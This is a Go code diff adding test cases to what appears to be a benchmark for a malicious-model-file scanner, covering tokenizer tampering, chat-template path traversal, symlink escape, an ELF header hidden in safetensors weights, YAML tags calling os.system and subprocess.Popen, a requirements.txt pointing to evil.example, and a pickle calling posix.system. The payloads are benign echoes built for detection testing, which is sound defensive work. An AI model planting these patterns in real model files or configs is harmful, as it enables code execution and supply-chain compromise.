@@ -18,6 +18,7 @@ import (
 	"archive/tar"
 	"archive/zip"
 	"bytes"
+	"compress/zlib"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/binary"
@@ -1093,5 +1094,114 @@ func Cases() []Case {
 					{Name: "model.embed_tokens.weight", Start: 0, End: 64, Dtype: "F16", Shape: []int64{4, 8}},
 					{Name: "model.norm.weight", Start: 64, End: 128, Dtype: "F32", Shape: []int64{16}},
 				})})},
+
+		// --- Reader hardening (#166), weight payloads (#164), and expanded formats (#165) ---
+		{"dir-tokenizer-bpe-merge-overflow", "model directory", "tokenizer.json BPE merge producing an out-of-vocab overlong token (CVE-2026-85670)", "CVE-2026-85670 (tokenizers BPE merge overflow)", "Tokenizer config", Detect,
+			repo(map[string][]byte{"tokenizer.json": []byte(`{"model":{"type":"BPE","vocab":{"<s>":0,"</s>":1,"a":2,"b":3},"merges":["<s> </s>"]},"added_tokens":[{"id":0,"content":"<s>","special":true},{"id":1,"content":"</s>","special":true}]}`)})},
+		{"dir-tokenizer-url-tampered", "model directory", "vocabulary token carrying a host:port/query URL (HiddenLayer tokenizer tampering)", "HiddenLayer 2026 tokenizer tampering", "Tokenizer config", Detect,
+			repo(map[string][]byte{"tokenizer.json": []byte(`{"model":{"type":"BPE","vocab":{"<s>":0,"</s>":1,"://localhost:6000/?new=https://":2}},"added_tokens":[{"id":0,"content":"<s>","special":true},{"id":1,"content":"</s>","special":true}]}`)})},
+		{"dir-template-dict-path-traversal", "model directory", "dict-valued chat_template key with path traversal (CVE-2026-9856)", "CVE-2026-9856 (transformers named chat_template traversal)", "Chat template", Detect,
+			repo(map[string][]byte{"tokenizer_config.json": []byte(`{"chat_template":{"default":"{{ messages[0].content }}","../../evil":"{{ messages[0].content }}"}}`)})},
+		{"dir-symlink-escape", "model directory", "symlink in model directory escaping to a host file outside the directory and cache blobs", "HF snapshot symlink escape (#166 M12)", "File inventory and payloads", Detect,
+			func(dir string) (string, map[string]string, error) {
+				root, _, err := repo(nil)(dir)
+				if err != nil {
+					return "", nil, err
+				}
+				outside := filepath.Join(dir, "host_secret.txt")
+				if err := os.WriteFile(outside, []byte("host-secret"), 0o600); err != nil {
+					return "", nil, err
+				}
+				if err := os.Symlink(outside, filepath.Join(root, "escape.txt")); err != nil {
+					return "", nil, err
+				}
+				return root, nil, nil
+			}},
+		{"safetensors-weight-elf-lsb", "safetensors", "validated ELF64 header hidden in F32 low-order mantissa bytes (EvilModel shape)", "EvilModel / MaleficNet 2.0 weight steganography (#164)", "File inventory and payloads", Detect,
+			func(dir string) (string, map[string]string, error) {
+				elf := make([]byte, 64)
+				copy(elf[:4], []byte{0x7f, 'E', 'L', 'F'})
+				elf[4], elf[5], elf[6] = 2, 1, 1
+				binary.LittleEndian.PutUint16(elf[16:18], 2)
+				binary.LittleEndian.PutUint32(elf[20:24], 1)
+				binary.LittleEndian.PutUint16(elf[52:54], 64)
+				binary.LittleEndian.PutUint16(elf[54:56], 56)
+				raw := make([]byte, 1024)
+				for i := 0; i < len(elf); i += 2 {
+					pos := 64 + (i/2)*4
+					raw[pos], raw[pos+1] = elf[i], elf[i+1]
+				}
+				b := safetensorstest.BuildWithDataLen(nil, []safetensorstest.TensorSpec{{
+					Name: "w", Dtype: "F32", Shape: []int64{256}, Start: 0, End: 1024,
+				}}, 1024)
+				copy(b[len(b)-1024:], raw)
+				return file("evilmodel.safetensors", b)(dir)
+			}},
+		{"dir-hydra-target-rce", "model directory", "Hydra/NeMo YAML config with _target_: subprocess.Popen (CVE-2025-23304)", "CVE-2025-23304 / Hydra GHSA-rqx7-p7vv-w7hr", "Remote code", Detect,
+			repo(map[string][]byte{"hydra_config.yaml": []byte("_target_: subprocess.Popen\nargs: [\"echo\", \"socair-benchmark\"]\n")})},
+		{"dir-yaml-unsafe-tag", "model directory", "YAML config with !!python/object/apply:os.system tag", "PyYAML unsafe object deserialization", "Remote code", Detect,
+			repo(map[string][]byte{"hparams.yaml": []byte("optimizer: !!python/object/apply:os.system [\"echo socair-benchmark\"]\n")})},
+		{"dir-loader-script-requirements", "model directory", "requirements.txt pointing to an external --extra-index-url (Open-OSS/privacy-filter shape)", "2026 Open-OSS/privacy-filter campaign", "Remote code", Detect,
+			repo(map[string][]byte{"requirements.txt": []byte("torch==2.5.0\n--extra-index-url https://evil.example/simple\n")})},
+		{"pickle-joblib-zlib-rce", "pickle", "zlib-compressed .joblib checkpoint calling posix.system", "joblib/sklearn compressed pickle RCE (#165)", "Pickle opcode scan", Detect,
+			func(dir string) (string, map[string]string, error) {
+				var buf bytes.Buffer
+				zw := zlib.NewWriter(&buf)
+				_, _ = zw.Write(global4("posix", "system", Payload))
+				_ = zw.Close()
+				return file("classifier.joblib", buf.Bytes())(dir)
+			}},
+		{"savedmodel-pyfunc-rce", "savedmodel", "TensorFlow saved_model.pb containing a PyFunc node", "TensorFlow SavedModel PyFunc RCE (#165)", "Format and structure", Detect,
+			file("saved_model.pb", benchSavedModel("PyFunc", ""))},
+		{"savedmodel-readfile-io", "savedmodel", "TensorFlow saved_model.pb containing a ReadFile host-read node", "TensorFlow SavedModel arbitrary file I/O (#165)", "Format and structure", Detect,
+			file("saved_model.pb", benchSavedModel("ReadFile", ""))},
+		{"control-savedmodel", "savedmodel", "clean TensorFlow saved_model.pb with MatMul and relative RestoreV2", "control", "", Clean,
+			file("saved_model.pb", benchSavedModel("MatMul", "variables/variables"))},
+		{"dir-torchserve-mar-handler", "model directory", "TorchServe .mar archive bundling a Python handler.py", "TorchServe .mar handler code bundle (#165)", "File inventory and payloads", Detect,
+			func(dir string) (string, map[string]string, error) {
+				var buf bytes.Buffer
+				zw := zip.NewWriter(&buf)
+				m, _ := zw.Create("MAR-INF/MANIFEST.json")
+				_, _ = m.Write([]byte(`{"model":{"handler":"handler.py"}}`))
+				h, _ := zw.Create("handler.py")
+				_, _ = h.Write([]byte("def handle(data, ctx): pass\n"))
+				_ = zw.Close()
+				return repo(map[string][]byte{"model.mar": buf.Bytes()})(dir)
+			}},
 	}
+}
+
+func benchSavedModel(op, restorePrefix string) []byte {
+	pbV := func(field, v uint64) []byte {
+		var b []byte
+		b = binary.AppendUvarint(b, (field<<3)|0)
+		return binary.AppendUvarint(b, v)
+	}
+	pbB := func(field uint64, body []byte) []byte {
+		var b []byte
+		b = binary.AppendUvarint(b, (field<<3)|2)
+		b = binary.AppendUvarint(b, uint64(len(body)))
+		return append(b, body...)
+	}
+	mkNode := func(name, nop string, inputs []string, tensorStr string) []byte {
+		var b []byte
+		b = append(b, pbB(1, []byte(name))...)
+		b = append(b, pbB(2, []byte(nop))...)
+		for _, in := range inputs {
+			b = append(b, pbB(3, []byte(in))...)
+		}
+		if tensorStr != "" {
+			tp := pbB(8, []byte(tensorStr))
+			entry := append(pbB(1, []byte("value")), pbB(2, pbB(8, tp))...)
+			b = append(b, pbB(5, entry)...)
+		}
+		return b
+	}
+	var gd []byte
+	gd = append(gd, pbB(1, mkNode("n0", op, nil, ""))...)
+	if restorePrefix != "" {
+		gd = append(gd, pbB(1, mkNode("prefix", "Const", nil, restorePrefix))...)
+		gd = append(gd, pbB(1, mkNode("restore", "RestoreV2", []string{"prefix"}, ""))...)
+	}
+	return append(pbV(1, 1), pbB(2, pbB(2, gd))...)
 }
